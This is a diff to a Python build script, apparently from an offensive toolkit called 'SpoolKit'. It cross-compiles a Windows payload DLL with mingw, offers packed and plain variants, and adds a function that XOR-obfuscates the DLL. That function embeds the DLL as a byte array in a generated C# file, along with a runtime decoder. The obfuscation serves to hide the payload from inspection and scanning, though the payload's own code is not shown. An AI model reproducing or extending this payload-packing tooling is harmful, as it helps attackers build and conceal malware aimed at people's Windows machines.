@@ -214,9 +214,29 @@ def build(gcc='x86_64-w64-mingw32-gcc', objcopy='objcopy',
     print('[+] built %s (%d bytes, variant %s)' % (out, os.path.getsize(out), variant))
 
 
+def embed(path=DLL, cs=os.path.join(HERE, 'Payload.cs'), key=0x3C):
+    """Embed the payload DLL into Payload.cs (XOR-obfuscated byte array).
+
+    Mirrors deploy.py so CI and local builds produce identical Payload.cs.
+    """
+    data = open(path, 'rb').read()
+    enc = bytes(b ^ key for b in data)
+    lines = [','.join(str(b) for b in enc[i:i + 24]) for i in range(0, len(enc), 24)]
+    with open(cs, 'w') as f:
+        f.write('// Auto-generated: embedded SpoolKit payload DLL (payload.dll), XOR-obfuscated.\n')
+        f.write('static class Payload\n{\n    static readonly byte[] Enc = new byte[]\n    {\n')
+        f.write(',\n'.join('        ' + l for l in lines))
+        f.write('\n    };\n')
+        f.write('    const byte Key = 0x%02X;\n' % key)
+        f.write('    public static byte[] Dll\n    {\n        get\n        {\n            var r = new byte[Enc.Length];\n            for (int i = 0; i < Enc.Length; i++) r[i] = (byte)(Enc[i] ^ Key);\n            return r;\n        }\n    }\n}\n')
+    print('[+] embedded payload (%d bytes, XOR key 0x%02X) -> %s' % (len(data), key, cs))
+
+
 if __name__ == '__main__':
     args = sys.argv[1:]
     gcc = 'x86_64-w64-mingw32-gcc'
+    objcopy = 'objcopy'
+    windres = 'x86_64-w64-mingw32-windres'
     variant = 'full'
     out = DLL
     demote = True
@@ -229,8 +249,10 @@ if __name__ == '__main__':
 
     if '--gcc' in args:
         gcc = next_of('--gcc', gcc)
+    if '--objcopy' in args:
+        objcopy = next_of('--objcopy', objcopy)
     if '--windres' in args:
-        windres = next_of('--windres', 'x86_64-w64-mingw32-windres')
+        windres = next_of('--windres', windres)
     if '--variant' in args:
         variant = next_of('--variant', variant)
     if '--out' in args:
@@ -239,4 +261,4 @@ if __name__ == '__main__':
         demote = False
     if variant not in ('packed', 'packed-x', 'plain', 'full', 'plain-full'):
         raise SystemExit('[!] unknown variant %r (packed, packed-x, plain, full, plain-full)' % variant)
-    build(gcc=gcc, windres=windres, variant=variant, out=out, demote=demote)
+    build(gcc=gcc, objcopy=objcopy, windres=windres, variant=variant, out=out, demote=demote)
